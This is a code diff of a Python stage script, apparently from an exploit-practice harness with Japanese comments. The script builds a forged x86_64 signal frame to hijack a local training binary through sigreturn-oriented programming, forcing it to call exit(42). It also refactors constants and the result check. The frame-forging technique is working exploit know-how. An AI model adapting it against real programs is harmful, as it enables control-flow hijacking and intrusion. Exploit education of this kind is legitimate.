@@ -34,21 +34,25 @@ from . import marker as stage_marker
 
 
 
+# x86_64 Linux UAPI `rt_sigframe` / `sigcontext` オフセット（`sigframe_dump_x64.c` で実測照合。T158）
 FRAME = 280          # rsp-8 がフレーム先頭 → syscall ガジェットのスロット = 280
-MCONTEXT = 48        # frame 先頭から ucontext の mcontext まで
+MCONTEXT = 48        # frame 先頭(pretcode 8B + uc_flags 8B + uc_link 8B + stack_t 24B) から uc_mcontext まで
 RAX = MCONTEXT + 104
 RDI = MCONTEXT + 64
 RIP = MCONTEXT + 128
 SEL = MCONTEXT + 144   # cs, gs, fs, ss（それぞれ uint16）
+USER_CS = 0x33         # 64-bit user mode CS selector
+USER_DS = 0x2B         # 64-bit user mode SS/DS selector
+SYS_EXIT = 60
 
 
 def build_frame(syscall, code=42):
     import struct
     f = bytearray(512)
-    f[RAX:RAX + 8] = p64(60)        # SYS_exit
+    f[RAX:RAX + 8] = p64(SYS_EXIT)
     f[RDI:RDI + 8] = p64(code)      # 終了コード
     f[RIP:RIP + 8] = p64(syscall)   # exit の syscall へ戻す
-    struct.pack_into("<HHHH", f, SEL, 0x33, 0, 0, 0x2b)   # cs=__USER_CS, ss=__USER_DS
+    struct.pack_into("<HHHH", f, SEL, USER_CS, 0, 0, USER_DS)
     return bytes(f)
 
 
@@ -82,12 +86,9 @@ def main():
     )
     # 題材は read(0, buf, 2048) なので、scanf("%s") と違って空白バイトの制約は無い
 
-    io = spawn("hello_srop", no_aslr=False)
-    io.send(payload)
-    io.shutdown("send")
-    io.recvall(timeout=5)
-    rc = io.poll()
-    io.close()
+    _out, rc = send_and_collect(
+        spawn("hello_srop", no_aslr=False), payload, timeout=5.0, decode=False, block=False, send_raw=True
+    )
 
     if rc == 42:
         print(stage_marker(14))
@@ -98,19 +99,5 @@ def main():
 
 
 def run() -> bool:
-    """段階を実行して成否だけを返す（CLI が RESULT 行を出す）。
-
-    旧スクリプトの `main()` は「成功なら return 0 / 失敗なら return 1」のもの、
-    何も返さず print で終わるもの、`sys.exit(0/1)` で終わるものが混在しているので、
-    3つとも同じ意味に畳む（None は成功、SystemExit はそのコード）。
-    """
-    try:
-        rc = main()
-    except SystemExit as e:
-        rc = e.code if isinstance(e.code, int) else (0 if e.code is None else 1)
-    if rc is None:            # 判定を返していない main は失敗扱い（以前は成功にしていた）
-        log.failure("main() が成否を返していない（run() が判定できない）")
-        return False
-    if isinstance(rc, bool):  # True/False を返す段階（mprotect）
-        return rc
-    return rc == 0            # 0/1 を返す段階
+    """段階を実行して成否を返す（T338）。"""
+    return run_main(main)
